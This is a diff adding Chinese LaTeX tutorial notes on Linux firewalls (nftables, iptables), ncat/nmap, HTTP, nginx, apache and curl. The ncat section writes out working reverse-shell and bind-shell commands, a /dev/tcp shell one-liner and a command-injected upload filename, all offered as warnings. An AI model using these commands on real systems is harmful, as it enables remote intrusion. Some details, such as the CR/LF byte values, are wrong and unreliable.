+  成 eno1 的 ip address，這要設定 ipv4 forwarding，如果有個 br0 是內部 private
+  network，很多網路例子是因為他們本來的 firewall 設定擋掉一堆 traffic ，因此會
+  多設一些 forward 讓 private public interface 互通，可以設也可以不設 forward
+  這個 hook，因為已經有 ipv4 forwarding 了。
+  \begin{verbatim}
+# nft add table nat
+# nft add chain nat masq '{ type nat hook postrouting priority srcnat; }'
+# nft add rule nat masq oif eno1 masquerade
+
+# nft add chain nat forward { type filter hook forward priority filter; }
+# nft add rule nat forward oif br0 iif eno1 accept
+# nft add rule nat forward oif eno1 iif br0 ct state related,established accept
+  \end{verbatim}
+   搞懂那些複雜資料結構定義剛開始不見得有用。
+
+  \subsubsection{iptables}
+  iptables 有預先設定的 table, chain, rule, target 可以用， 很顯然易見的就是
+  如果只是單純的 filter 某個進來的 packet，就用 filter table 的 INPUT chain，
+  然後根據 rule 來作 ACCEPT 等的 target。比較常用的是 filter, nat 的 table。
+  \begin{itemize}
+    \item table\\
+      在 iptables 中有些已經事先建立好的 table ，如 filter table, nat table
+      ，但 nftables 並沒有預先設好的 table ，他把 iptables 分類變成新的架構
+      名詞，只是保留了 table chain rule 這樣的資料庫架構，這也是兩者命令列上
+      很大的差異。
+    \item chain\\
+      packet 進出 event 發生的不同分類，一樣 iptables 有預先設定的 chain，
+      nftables 把這 event 變成叫做 hook，發生 event 時， kernel 內對應的
+      callback 呼叫， 目前 iptables 預設就有的 table 與 chain 有
+      \begin{itemize}
+        \item filter - 這就是一般網路檢查 packet 的 filter 分類，也是內定的
+          table。 iptables 命令不指定 -{}-table 就自動用 filter 這 table.
+          \begin{itemize}
+            \item INPUT 進來
+            \item OUTPUT 出去
+            \item FORWARD forward
+          \end{itemize}
+        \item nat - 這是用來作 NAT 網路的使用分類
+          \begin{itemize}
+            \item PREROUTING 進來
+            \item OUTPUT 出去
+            \item POSTROUTING 出去
+          \end{itemize}
+        \item mangle - 這是用來改變網路 routing 的 table。
+          \begin{itemize}
+            \item PREROUTING 進來
+            \item OUTPUT 出去
+            \item INPUT 進來
+            \item FORWARD forward
+            \item POSTROUTING 出去
+          \end{itemize}
+        \item raw - 用來關掉特定 packet 的網路 connection 追蹤功能。
+          \begin{itemize}
+            \item PREROUTING 進來
+            \item OUTPUT 出去
+          \end{itemize}
+      \end{itemize}
+    \item rule\\
+      這是 filter 的條件。rule 在前面的符合後就執行，不再考慮後面的 rule 了
+      ，所以排列rule是有順序的。
+    \item target (action)\\
+      真正動作分類，iptables 也有一些預先建立的，不同 table 有不同動作，filter
+      table 有 ACCEPT, DROP, QUEUE, or RETURN。nat table 有 SNAT, DNAT,
+      MASQUERADE 等等。 其實也就是他對 packet 流進流出分析得到的簡約資料結
+      構架構，
+  \end{itemize}
+  最基本的命令參數
+  \begin{itemize}
+    \item -{}-list, -L\\
+      列出所有filter table的rules，如果要列出 nat 的rule，就多加 iptables
+      -{}-table nat -{}-list，通常用 iptables -vnL 表示使用數值表示看所有的
+      rules。
+    \item -{}-flush, -F\\
+      砍掉所有的 rules, 清掉 nat, 清掉 nat 所有 chain, 清掉 counter 用
+      -{}-zero
+      \begin{verbatim}
+# iptables --table nat --flush; iptables -t nat -X; iptables --table nat --zero
+      \end{verbatim}
+    \item -{}-table, -t\\
+      指定 table，不指定自動是 filter table。
+    \item -{}-match, -m\\
+      filter table 中定要用 match，做為 rule 指定條件特別 module 的篩選條件
+    \item -{}-append, -A\\
+      增加 rule 到一個 table,chain
+    \item -{}-delete, -D\\
+      砍掉 rule
+    \item -{}-insert, -I\\
+      rule 是有順序的，用 -I 來放在 rule 最前面
+    \item 使用 iptables-save 與 iptables-restore 命令，分別是把目前的 iptables
+      rules 存成一個檔，每一行就是 rules 的順序，1,2,3...這樣下來後，將來可以
+      用iptables-restore 回復。
+  \end{itemize}
+  請看例子，從 -{}-append 後是 rule 用 jump 做動作 (target)
+  \begin{verbatim}
+# iptable --table filter --append INPUT
+    --in-interface eth0 --protocol tcp
+    --source 192.168.1.100 --destination 10.10.10.100
+    --jump DROP
+    \end{verbatim}
+  加一條規則到 filter 的 INPUT 這個chain，只要看到從 eth0 進來的，source
+  是 192.168.1.100，destination 是 10.10.10.100 的 TCP traffic 就丟掉。
+  \\\\
+  砍掉 rule 通常要用 rule id，例如 nat 的 PREROUTING chain 的第一條rule.
+    \begin{verbatim}
+# iptables -t nat --delete PREROUTING 1 
+    \end{verbatim}
+  幾乎常用的就這幾個選項。
+  \\\\
+  filter table 中符合-{}-match 的條件參數，需要先指定一個 module，再指定條件
+  ，等於 protocol 是內定的 match 的模組而已。 man iptables-extensions 可以看
+  到所有 modules, 一些重要模組 module 與用上該模組後可以用的後面選項
+  \begin{itemize}
+    \item connbytes
+      \begin{itemize}
+        \item -{}-connbytes
+        \item -{}-connbytes-dir
+      \end{itemize}
+    \item connlimit
+      \begin{itemize}
+        \item -{}-connlimit-above
+      \end{itemize}
+    \item ipv4options
+      \begin{itemize}
+        \item -{}-rr ipv4 的 header 中的 ipv4options 中有 RR flag。
+        \item -{}-ts ipv4 中 option 的 timestamp
+      \end{itemize}
+    \item mac
+      \begin{itemize}
+        \item -{}-mac-source
+      \end{itemize}
+    \item multiport
+      \begin{itemize}
+        \item -{}-sports port,port,port:port 如果指定的 port 沒有連續，不能用
+          port:port 就要用這個。
+        \item -{}-dports
+        \item -{}-ports
+      \end{itemize}
+    \item owner
+      \begin{itemize}
+        \item -{}-uid-owner
+        \item -{}-pid-owner
+      \end{itemize}
+    \item string
+      \begin{itemize}
+        \item -{}-from
+        \item -{}-to
+        \item -{}-string
+      \end{itemize}
+    \item state
+      \begin{itemize}
+        \item -{}-state
+      \end{itemize}
+    \item tcp
+      \begin{itemize}
+        \item -{}-sport source port
+        \item -{}-dport destination port
+        \item -{}-syn 在tcp packet的syn bit有設定時
+      \end{itemize}
+    \item udp
+      \begin{itemize}
+        \item -{}-sport source port
+        \item -{}-dport destination port
+      \end{itemize}
+  \end{itemize}
+  例如如果 packet 中的 ipv4 options 中有 rr 這個 bit 的話就丟掉。
+  \begin{verbatim}
+# iptables --append INPUT \
+      --match ipv4options --rr --jump DROP
+  \end{verbatim}
+  如果平均 packet size 從10000 到 100000 的都 drop 掉，用分號表示 range。
+  \begin{verbatim}
+# iptables --append INPUT \
+      --match connbytes --connbytes 10000:100000 --connbytes-dir both
+      --jump DROP
+  \end{verbatim}
+  其中 -{}-match tcp 等於是 -{}-protocol tcp， 同理只要用上 -{}-protocol
+  udp, -{}-match udp 也可以不用出現在 CLI 中
+  \begin{verbatim}
+# iptables --append INPUT \
+    --protocol tcp --dport 21:23 --jump DROP
+
+# iptables --append INPUT \
+    --in-interface eth0 --match state --state RELATED,ESTABLISHED -j ACCEPT
+  \end{verbatim}
+  除了 filter table 外，nat table 也是最常用的 table，不需要 -{}-match 選項，
+  在 iptables 的 nat table 裡面，他把只改變單一 source 的 target 稱為 SNAT，把
+  只改變單一 destination 的 target 稱為 DNAT，
+  \begin{verbatim}
+# iptables -A PREROUTING -t nat -p tcp \
+    -d 1.2.3.4 --dport 12345 -j DNAT --to-destination 192.168.2.10:54321
+# iptables -A POSTROUTING -t nat -p tcp \
+    -d 192.168.2.10 --dport 54321 -j SNAT --to-source 192.168.2.5
+  \end{verbatim}
+  如果是一票 address 都要轉換的就 NAT IP MASQUERADE，所以如果是台灣所謂的
+  ip 分享器，就要用 NAT IP masquerade，這會需要兩個 interface，eth0 對外，
+  eth1 是 private network, 從 eth0 eth1 要轉傳要設定 ipv4 forwarding ，
+  出去 eth0 需要 masquerade，然後 eth0 進來出去 eth1 時要 forward 接受，
+  eth1 進來要出 eth0 時，其實 forward 也可以不設 
+  \begin{verbatim}
+# iptables -A FORWARD -i eth1 -o eth0 -j ACCEPT 
+# iptables -A FORWARD -i eth0 -o eth1 -m state --state RELATED,ESTABLISHED -j ACCEPT 
+# iptables --table nat --append POSTROUTING \
+      --out-interface eth0 --jump MASQUERADE
+  \end{verbatim}
+  masquerade 在 POSTROUTING 有效， 表示在routing的分析後，要改變 eth0 出去
+  packet 的 source ip.
+  \\\\
+  要看內定 filter table 的 FORWARD chain rules, -n numeric 在很多選項都是顯示
+  ip 位址意思
+  \begin{verbatim}
+# iptables -L FORWARD -n -v
+  \end{verbatim}
+  要看所有 nat table 的設定，通常 port forwarding,  NAT IP masquerade 都用這個
+  \begin{verbatim}
+# iptables -t nat -L -n -v
+  \end{verbatim}
+  iptables 中的 rule 順序是只要 packet 符合這個 rule，就執行這個rule，然後就
+  不再看別的 rule 了，(這也是對的，要不每個 packet 都要看每個 rule 則前後矛盾
+  情況取捨會有問題)，所以 rule 的順序很重要。所以如果要 prepend第一條 rules，
+  就用 -I 或者 -{}-insert。
+  \begin{verbatim}
+# iptables -I INPUT 1 -i lo -j ACCEPT
+  \end{verbatim}
+
+  \subsection{nmap/ncat 與 socat}
+  nmap/ncat(或者有的是 netcat, nc) 是用來做掃描，監視，或 TCP/UDP connection
+  的中繼代理 process，之前的 tcpdump, netfilter 都需要真的 connection 應用，
+  ncat 可以很快的啟動一個 TCP/IP 應用 connection，通常就是 client/server 應用
+  ，然後只是單純的把 stdio 或者任何 file stream 的 input/output 跟 connection
+  的 pdu 關聯起來，讓修改變得很直觀。
+  \\\\
+  ncat 把 stdio 做為 connection 的 input/output
+  \begin{itemize}
+    \item listen/server mode，用 -l。
+      \begin{verbatim}
+# ncat -l 10.0.0.45 80
+      \end{verbatim}
+    \item connect/client mode，開 connection 到一個等待的 TCP/UDP service。
+      \begin{verbatim}
+# ncat 10.0.0.45 80
+      \end{verbatim}
+  \end{itemize}
+  則兩個的 stdio 就連起來 port 80 的 in/out，server 打打字，就可以在 client
+  stdout 看到。
+  \begin{itemize}
+    \item -v verbose
+    \item -u udp
+    \item -U unix domain socket
+    \item -e -{}-exec
+    \item -c -{}-sh-exec
+    \item -k -{}-keep-open
+    \item -p -{}-source-port port
+    \item -w -{}-wait
+    \item -{}-send-only
+    \item -z zero I/O, report status only
+  \end{itemize}
+  玩弄其他的 inpupt/output，在 8080 上建立一個 server，並且轉到 192.168.1.200
+  的 TCP port 80
+  \begin{verbatim}
+# ncat -l 8080 | ncat 192.168.1.200 80
+  \end{verbatim}
+  建立一個 fifo，這樣就有兩個 fd，然後用 ncat 建立一個轉傳的 socket
+  \begin{verbatim}
+# mkfifo 2way
+$ ncat -l 8080 0<2way | ncat 192.168.1.200 80 1>2way
+  \end{verbatim}
+  掃描 port 80 到 100，這等於 nmap 掃描，等待 timeout 1 秒用 -w
+  \begin{verbatim}
+# ncat -zv 192.168.1.248 80-100
+# ncat -zvu -w1 10.0.0.10 1-1000
+  \end{verbatim}
+
+  建立一個 UNIX domain socket 檔
+  \begin{verbatim}
+$ ncat -lU /tmp/my.sock
+  \end{verbatim}
+
+  傳檔，不需要啟動 ftp protocol 就自己的 in/out 就能傳檔
+  \begin{verbatim}
+$ ncat 192.168.1.100 8080 --send-only < data.txt
+$ ncat -lv 12345 | tar -xfv
+$ cat /dev/hda | bzip2 | ncat --send-only host2
+$ tar czv <files> | ncat -v 10.0.0.10 1234
+  \end{verbatim}
+
+  在 host1 host2 host3 別的機器上，接住傳來檔案
+  \begin{verbatim}
+host3$ ncat -l --broker
+host2$ ncat host3 > outputfile
+host1$ ncat --send-only host3 < inputfile
+$ ncat -l 12345 > my.tar.gz
+  \end{verbatim}
+
+  從 10.0.0.10 UDP 12345 接收音樂 stream，並且轉給 mplayer 撥放
+  \begin{verbatim}
+$ ncat -u 10.0.0.10 12345 | mplayer
+  \end{verbatim}
+
+  總之就是 stdout, stdin 的 socket, file descriptor 的導向，ncat 執行程式的導向
+  ，這很多是 security 問題來源，所以 embedded 系統內絕對不能放 ncat 這種工具。
+  \begin{verbatim}
+$ ncat -l 10000 -e /bin/bash
+$ ncat -l -k 8080 -e /bin/bash
+  \end{verbatim}
+  執行 bash 的 stdin, stdout， 並且建立在 10.0.0.100 的 tcp port 4444
+  \begin{verbatim}
+$ ncat 10.0.0.100 4444 -e /bin/bash
+  \end{verbatim}
+
+  與 ssl 搭配
+\begin{verbatim}
+$ ncat --ssl
+$ ncat --listen --ssl --ssl-cert test-cert.pem --ssl-key test-key.pem.
+\end{verbatim}
+
+  port forward
+  \begin{verbatim}
+# ncat -u -l  80 -c  'ncat -u -l 8080'
+  \end{verbatim}
+
+  玩弄 http
+  \begin{verbatim}
+# while true; do ncat -l 8080 < index.html; done
+# printf "GET / HTTP/1.0\r\n\r\n" | ncat google.com 80
+  \end{verbatim}
+
+  連 google.com 試試看
+  \begin{verbatim}
+  $ nc www.google.com 80
+HEAD / HTTP/1.0
+
+HTTP/1.0 301 Moved Permanently
+Location: http://www.google.com/
+Date: Sat, 24 Feb 2018 02:11:33 GMT
+Expires: Mon, 26 Mar 2018 02:11:33 GMT
+Cache-Control: public, max-age=2592000
+Server: gws
+X-XSS-Protection: 1; mode=block
+X-Frame-Options: SAMEORIGIN
+Content-Length: 219
+Content-Type: text/html; charset=UTF-8
+Via: 1.0 sjc5-dmz-wsa-2.cisco.com:80 (Cisco-WSA/X)
+Connection: close
+  \end{verbatim}
+  玩弄 ssh
+  \begin{verbatim}
+$ nc 10.0.2.15 22
+SSH-2.0-OpenSSH_7.4
+
+Protocol mismatch.
+  \end{verbatim}
+
+  在 shell 命令環境中連結網路 socket 或者重導 socket 到一個檔案或者遠端，則
+  兩個 process 可以透過這個檔案或者重導，做彼此溝通，最有名的就是用 bash
+  重導，reverse shell interaction，使用 -e 選項執行程式
+  \begin{verbatim}
+( 在自己這端port 8000 listen)
+$ nc -l -p 8000 -vvv
+(在想要偷進去的host端，或者用 nc -c bash 10.0.2.15 8000)
+$ nc -e bash 10.0.2.15 8000
+  \end{verbatim}
+  則在 10.0.2.15 上面打 ls /, 甚至 touch haha 都可以在遠端產生我們想要的 shell
+  效果。非常可怕。這也是很多 hacker 用的路數之一，例如 browser upload 檔案時，
+  故意把檔名叫 'xxx; nc -e /bin/sh 10.0.2.15 8000' ,  則如果遠端笨笨的有裝 nc,
+  然後 backend 程式沒有檢查就抓了檔名用 shell 執行了nc, 那就遠端 8000 port 就
+  可以亂搞了。甚至沒有 nc，都可以用 shell exec 來執行 file descriptor 導向
+  \begin{verbatim}
+# 0<&196;exec 196<>/dev/tcp/10.0.2.15/8000; sh <&196 >&196 2>&196
+  \end{verbatim}
+  bind shell 則是顛倒過來，在遠端 listen 一個 localhost 的 port 並且導到網路
+  的某個 port
+  \begin{verbatim}
+(在想要偷進去的host端，有的localhost會有ipv6, 所以特別指定 ipv4)
+# nc -4 -lvp 8000 -e bash
+(在自己這端)
+# nc 10.0.2.15 8000
+  \end{verbatim}
+所以他可以用來傳檔
+  \begin{verbatim}
+$ nc -lvp 8080 > /root/Desktop/transfer.txt
+$ nc 10.0.2.15 8080 < /root/Desktop/transfer.txt
+  \end{verbatim}
+  在 virtualization 中有些 process 溝通是透過 unix domain socket, 也可以用
+  ncat 送東西進去 socket file, 例如想關掉一個 vm，可以 qemu 起來時特別開通一條
+  monitor socket, 然後透過他可以用 shell script 控制他，例如。
+  \begin{verbatim}
+$ qumu ... -monitor unix:/tmp/file.mon,server,nowait ...
+$ echo system_reset | socat - UNIX-CONNECT:/tmp/file.mon
+$ echo "poweroff" | ncat -U /tmp/monitor.sock
+  \end{verbatim}
+  總之他就是一個像 shell 重導檔案的功能，本來 socket 回傳的就是個 file
+  descriptor，就是在這些 fd 傳來傳去，所以很可怕，要特別小心 overflow, 或者
+  網路送進特別的字串，想要攻擊系統。
+
+  \subsubsection{nmap scan}
+  nmap 對網路做 port scan，之前 netstat/ss 只是對本機做掃描，nmap 可以對外面
+  機器做掃描，nmap 基本 scan 選項也跟其他很像 -4 -6 -n -t -u -U 等都一樣意思
+  \begin{itemize}
+    \item -s scan
+    \item -S tcp syn
+    \item -A firewall 
+    \item -P ping, 各種 TCP, UDP ping，包括 SYN，ACK 的
+    \item -p tcp port, T: TCP, U: UDP, S: SCTP, or P: IP Protocol，例如
+      U:53,111,137,T:21-25,80,139,8080
+    \item -v verbose
+  \end{itemize}
+  針對 10.0.0.0 網路掃出 ssh 是 open 的 IP。
+  基本 nmap scan
+  \begin{itemize}
+    \item TCP port scan\\
+      nmap -sV localhost
+  \begin{verbatim}
+$ nmap -p 22 --open 10.0.0.0/24
+  \end{verbatim}
+  \begin{verbatim}
+# nmap -sT 10.0.0.128
+  \end{verbatim}
+    \item ping scan\\
+      nmap -sP 10.0.0.0/24
+    \item no ping scan\\
+      nmap -PN 10.0.0.0/24
+    \item ping scan 使用 icmp echo\\
+      nmap -sn -PE 10.0.0.0/24
+    \item ping scan 使用 TCP timestamp\\
+      nmap -sn -PP 10.0.0.0/24
+    \item OS scan\\
+      nmap -O 10.0.0.0/24
+    \item 用 SYN 檢查 TCP port\\
+    \item 存檔\\
+      nmap -oN <output.txt> <target>
+  \end{itemize}
+
+  \subsubsection{nmap script}
+
+  \subsection{統計測量}
+  \begin{itemize}
+    \item lnstat 是個 layer 2 的統計資訊
+    \item netperf
+    \item iperf3
+  \end{itemize}
+
+\section{上層網路應用}
+應用軟體多為 server 或 embedded 系統需要的
+
+
+
+  \subsection{INETD, FTP,TFTP,Telnet}
+  一些古早 application 層以上應用
+
+  \subsubsection{inetd, xinetd}
+  inetd xinetd 是古早的 tcp/ip 服務程式的總管，以前的服務認為只有少數連線，
+  為了減少 CPU 負擔，所以是有人連線，才去把 service daemon 叫起來，這後來
+  在現代使用情境中，已經很少，但碰到古老 distro，或者 embadded 系統有可能
+  會看到。
+  \\\\
+  古早基本的網路應用，但都是不安全的沒有加密保護的
+  \begin{itemize}
+    \item telnet TCP 連線，在一些 terminal 連線上還是常用。
+    \item ftp 檔案傳輸。
+    \item tftp 無須密碼的檔案傳輸，這用在很多 lab，區域網路檔案傳輸
+      ，設備 firmware 升級，pxeboot 等應用。
+  \end{itemize}
+  telnet 不只是連上 telnet serve port 23 其實是可以連到任何 TCP port，例如
+  2024，這樣的 stdio 就變成遠方 server 的命令對話
+  \begin{verbatim}
+# telent 10.10.10.100 2024
+telnet>
+  \end{verbatim}
+
+  \subsection{HTTP}
+  HTTP 是個 client/server 分類的網路 application layer 服務，使用 TCP 80 做為
+  傳輸管理， 重要版本
+  \begin{itemize}
+    \item 1.0 才有 header 與 status code。
+    \item 1.1 才有 persistent connection，因為 1.1 以前每次 server 回應後，就
+      會關掉 TCP connection，每次都要重新 TCP connection，導致效率很差，1.1 後
+      client 不需要每次都做 TCP 3 way handshake。
+    \item 2 才有多工傳輸 multiplexing 與 binary framing，每次的 connection，可
+      以有多個 HTTP response/request。
+    \item 3 不同的 transport layer 叫 QUIC，這是基於 UDP 的新 layer 4，
+      更可靠但快速的 connection
+  \end{itemize}
+  stateless 表示接收端並無法追蹤保持上一次 request 結果的狀態，只能靠發送端每
+  次傳送一個相對性的狀態識別，每次的 request 都是獨立 isolated 的，HTTP 本身
+  就是 stateless 的 protocol。
+  \\\\
+  HTTP 傳來傳去的兩端 protocol，其實也就是跨機器的多 process 溝通，IPC (
+  Inter process communication)，這些高階的 IPC，傳輸單位都是所謂 message，一次
+  整個傳遞稱 message，由以下組成
+  \begin{itemize}
+    \item header，兩邊 protocol 的主要資訊，這只是類似命令，控制，錯誤訊息等
+      protocol 需要的分類。
+    \item body，傳輸的主體內容，也就是以前的 protocol header 後面跟著的
+      payload。
+  \end{itemize}
+  header 只是類似文字行的資訊，並沒有以前那些 TCP/IP header 1bit 1bit 的奇怪
+  encode 解釋，而且每行的定義不是 UNIX 的 newline \verb=0x13= 而已，而是 DOS
+  的 carriage return 0x10 與 line feed 0x13，由以下組成
+  \begin{itemize}
+    \item start line\\
+      包含 method 的 request 行，與有 status code 的 response 行。例如
+      request 的 GET method
+      \begin{verbatim}
+GET /customer/123 HTTP/1.1
+      \end{verbatim}
+      response 400 status code 的 start line 例子
+      \begin{verbatim}
+HTTP/1.1 400 Bad Request
+      \end{verbatim}
+    \item \href{https://en.wikipedia.org/wiki/List_of_HTTP_header_fields}
+      {header fields}\\
+      RFC 9110 9111 定義的多行的 header，由多行的 key: value 組成，分 request
+      與 response header fields。 常看到 request 的例如
+      \begin{verbatim}
+Host: www.example.com
+Accept-Language: en
+User-Agent: Mozilla/5.0
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+      \end{verbatim}
+      response header fields
+      \begin{verbatim}
+Date: Mon, 23 May 2005 22:38:34 GMT
+Content-Type: text/html; charset=UTF-8
+Content-Length: 155
+      \end{verbatim}
+    \item empty line\\
+      一行空白行表示 header 結束，所以最後一行 header fields 後面通常都接
+      \verb=\r\n\r\n= 做為 header 結束，而 header 結束後，就是真正的 body
+      部份。
+  \end{itemize}
+  HTTP 定義的 request methods 表示想要對 server resource 執行的動作，
+  HTTP/1.1 才正式定義有 PUT DELETE CONNECT OPTIONS TRACE
+  \begin{description}
+    \item [GET] 取得 resource，這比較好的是能作 caching。
+    \item [HEAD] 與 GET 一樣，但 response 不應該含有 body，通常只想得到
+      header fields 的資料時，例如 status code 或者先拿到傳送檔案的長度
+      Content-Length 時，先用 HEAD 就好。
+    \item [POST] 通常是希望處理遠端 resource，所以也能做跟 GET 一樣功能，
+      但不一樣的是 GET 只拿資料，不改變 status，但 POST 多會做動作改變遠端
+      resource 的狀態，例如讓遠端 server 送 email，線上交易等等動作。
+    \item [PUT] 這是 create 或者 update 一個 resource，跟 POST 不一樣的是
+      PUT 會特別指定 resource 的 location。
+    \item [DELETE] delete 一個 server resource。
+    \item [CONNECT]
+    \item [OPTIONS]
+    \item [TRACE]
+    \item [PATCH]
+    \item [QUERY]
+  \end{description}
+  這些 request methods 後來用來傳遞遠端呼叫的抽象化，例如處理資料庫的方法
+  多只是 CRUD (create, read, update, delete)，這些都能涵蓋。
+  \\\\
+  而 \href{https://en.wikipedia.org/wiki/List_of_HTTP_status_codes}
+  {status code} 在 response start line 內，表示 response 的結果，有以下常看到的
+  \begin{itemize}
+    \item 100 Continue，1xx 表示 information 資訊通知。
+    \item 200 OK，2xx 表示成功，但有些更細部的分類，像 204 No Content。
+    \item 300 Multiple Choices，3xx 表示重新導向 redirect 了。
+    \item 400 Bad Request，4xx 表示 client error，例如最常聽到的 403 Forbidden
+      ，404 Not Found。
+    \item 500 Internal Server Error，5xx 表示 server error，501 表示 not
+      implemented，503 表示 service unavailable。
+  \end{itemize}
+  一個通常的 HTTP request/response 來回例子，request 要求 
+  \begin{verbatim}
+GET / HTTP/1.1
+Host: www.example.com
+User-Agent: Mozilla/5.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-GB,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+
+  \end{verbatim}
+  response 回覆含 body
+  \begin{verbatim}
+HTTP/1.1 200 OK
+Date: Mon, 23 May 2005 22:38:34 GMT
+Content-Type: text/html; charset=UTF-8
+Content-Length: 155
+Last-Modified: Wed, 08 Jan 2003 23:11:55 GMT
+Server: Apache/1.3.3.7 (Unix) (Red-Hat/Linux)
+ETag: "3f80f-1b6-3e1cb03b"
+Accept-Ranges: bytes
+Connection: close
+
+<html>
+  <head>
+    <title>An Example Page</title>
+  </head>
+  <body>
+    <p>Hello World, this is a very simple HTML document.</p>
+  </body>
+</html>
+  \end{verbatim}
+
+  \subsubsection{URL}
+
+
+  \subsubsection{HTTPS}
+  http 原本是沒有加密的，東西在網路上丟來丟去，如果有機密的資訊，像信用卡資料
+  ，個人身分證，登錄密碼等等都其實會被監聽看到，因此使用 HTTP + TLS 傳輸就成
+  為現代 HTTP 傳輸必要手段，以 https 表示。
+
+  \subsubsection{HTTP caching}
+  HTTP server 既然有一堆資料 request，所以也有 cache 使用的需求，稱為 http
+  proxy，而且是 server side 與 client side 都可以有的 http proxy。
+
+  \subsubsection{Server CGI}
+  CGI (common gateway interface) 程式是 server 那端可以由 http server
+  另行 fork 呼喚其他程式的通用 protocol 設定， 像如何傳遞程式的參數等等，
+  等於遠端藉由 http server 呼叫其他功能，像資料庫存取等等，任何 CGI 程式送
+  到 stdout 的東西會轉送到 browser，而 client 由 GET/POST 送過來的會變成
+  外在程式的 stdin。
+
+  \subsubsection{Restful web API}
+  由於 https 能傳送資料，所以就變成可以傳送遠端函式呼叫的工具，這在古時候統
+  稱 RPC (remote procedure call)，但用 HTTP method 的 GET/POST 等命令，就變
+  成特別的呼叫，Restful web API 就是制定一個格式的呼叫方法，希望大家能遵守。
+  \\\\
+  http server 現在有兩個常用的，設定上最簡單就是
+  \begin{itemize}
+    \item DocumentRoot 在哪
+    \item https TLS 傳輸怎麼設定
+    \item cgi 程式如何呼叫
+    \item 基本 http authentication
+    \item 做為跳板的 http/https proxy/cache server
+  \end{itemize}
+
+  \subsubsection{nginx}
+  2004 年出現的 http server，有 built-in 的 cache 系統，還有每次的 request
+  不會啟動新 process/thread，一般用在網路 edge 段 request 量龐大但小型執行，
+  如果網頁內容長年變化不大，需要 proxy/cache 系統的，也有不錯的表現。
+  \\\\
+  在 /etc/nginx/conf.d/ 下，組態檔有點像 C，以 ; 還有中括號組成 statment，設定
+  基本的 port，documentRoot
+  \begin{verbatim}
+server {
+    listen 8080;
+    server_name example.com www.example.com;
+
+    root /var/www/example.com;
+    index index.html;
+
+    location / {
+        root /data/www
+        try_files $uri $uri/ =404;
+    }
+
+    location /images/ {
+        root /data/images;
+    }
+}
+  \end{verbatim}
+  設定 nginx 擅長的 proxy
+  \begin{verbatim}
+location / {
+    proxy_pass http://localhost:8080;
+}
+  \end{verbatim}
+  命令列可以送動作選項
+  \begin{verbatim}
+# nginx -s <signal>
+# nginx -s stop
+# nginx -s reload
+  \end{verbatim}
+  或者應該用 systemctl 啟動停止系統 service
+  \begin{verbatim}
+# systemctl restart nginx
+  \end{verbatim}
+  其他基本功能
+  \begin{itemize}
+    \item https ssl/tls\\
+      現在連線都要求加密連線，ssl 模組在
+    \item userdir\\
+      把userdir功能打開，也就是每個user可以用
+      http://xx.xx.xx/\~{}uid 來access自己的\$HOME/public\_html目錄。
+      另外有時會用到proxy功能。
+    \item cgi/php/perl\\
+      最常用的就是外部呼叫的模組，從這邊呼叫外部處理程式，連結資料庫是最通常的
+      web 應用了。
+      \\\\
+      另外 nginx 擅長的 fastcgi proxy
+    \item 基本 http authentication\\
+      需要密碼才能連線
+    \item proxy 設定
+  \end{itemize}
+
+  \subsubsection{apache}
+  有名的 http server 2.x 版，要注意的是除了主程式外，apache 提供了很多的
+  module 模組，很多模組提供了一些個別的控制功能，例如呼叫 php, 使用 proxy
+  等等。也就是額外的雜七雜八功能，apache 主程式不處理，有需要的使用者再把
+  他掛進來。所以設定上主要是這些模組。這些模組都是 c 語言寫，compile 成\ .so
+  檔案的，以 \verb=mod_xxx.so= 為名，而相對應的 conf 檔案，就是\verb=mod_=
+  後面的名字 xxx.conf，裡面有些參數要傳給這些模組的。所以要對每個個別模
+  組的參數了解並設定。
+  \\\\
+  在主設定檔中用 LoadModule 來 load 進要的\ .so 檔案，並且在設定檔中以
+  <ifModule > </ifModule> 來設定。
+  \begin{itemize}
+    \item debian\\
+      \begin{itemize}
+        \item /etc/apache2/httpd.conf ：主設定檔，例如 DocumentRoot 的設定等等。
+        \item /etc/apache2/conf.d ：文字檔，設定個別模組的權限等等。
+      \end{itemize}
+      site-available 與 site-configure 分別表示系統上可以外掛的模組，
+      與目前掛上的模組，通常是想要什麼就從 site-configure symbolic link
+      到 site-available. 模組的 conf 檔案都寫好了，只要 sym link 過來就好。
+    \item redhat, fedora, almalinux, rocket, centos\\
+      \begin{itemize}
+        \item /etc/httpd/conf/httpd.conf ：主設定檔，例如 DocumentRoot 的設定
+          等等。 但是裡面也有個別模組的設定。
+        \item /etc/httpd/conf.d/ : 文字檔，設定個別模組的權限等等。
+      \end{itemize}
+  \end{itemize}
+
+  其他基本功能
+
+  \begin{itemize}
+    \item https ssl/tls\\
+      現在連線都要求加密連線，ssl 模組在
+      \begin{verbatim}
+mod_ssl.so
+      \end{verbatim}
+    \item userdir\\
+      把userdir功能打開，也就是每個user可以用
+      http://xx.xx.xx/~uid 來access自己的\$HOME/public\_html目錄。
+    \item cgi/php/perl\\
+      最常用的就是外部呼叫的模組，從這邊呼叫外部處理程式，連結資料庫是最通常的
+      web 應用了。
+    \item 基本 http authentication\\
+      需要密碼才能連線
+      httppasswd
+    \item proxy 設定
+  \end{itemize}
+
+  \subsubsection{curl}
+  http client 的 CLI 工具有 curl，可以直接得到 http response，這在做 RESTful
+  API 測試等等也很好用。
+  \begin{verbatim}
+$ curl https://example.com
+  \end{verbatim}
+  基本 HTTP 與檔案下載
+  \begin{itemize}
+    \item -L, -{}-location 重新導向\\
+      curl -L https://example.com，在 server 回 status 301 302 時，自動導向
+      新的網頁。
+    \item -o, -{}-output 使用新名字下載檔案\\
+      curl -o new-name.txt https://example.com/file-name.txt
+    \item -O, -{}-remote-name 下載檔案並保持原本 server 上檔名\\
+      curl -O https://example.com/file-name.txt
+    \item -C, -{}-continue-at 繼續之前斷掉的下載\\
+      curl -C - -O https://example.com/file-name.txt
+    \item -u, -{}-user 使用 sftp 下載\\
+      curl -u username sftp://10.10.10.100/\~{}/myfile
+    \item -u -{}-key 用 scp 下載\\
+      curl -u username -{}-key \~{}/.ssh/id\verb=_=rsa scp://10.10.10.100/\~{}/myfile
+  \end{itemize}
+
+  curl 與 HTTP method 使用，這可用在上傳檔案與 Restful API 使用
+  \begin{itemize}
+    \item -X, -{}-request, 使用 method，-d, -{}-data -H, -{}-header \\
+      \begin{verbatim}
+$ curl -X POST https://example.com \
+    -H "Content-Type: application/json" \
+    -d '{"name": "John", "role": "CEO" }'
+      \end{verbatim}
+      或者基本的 URL 傳遞參數
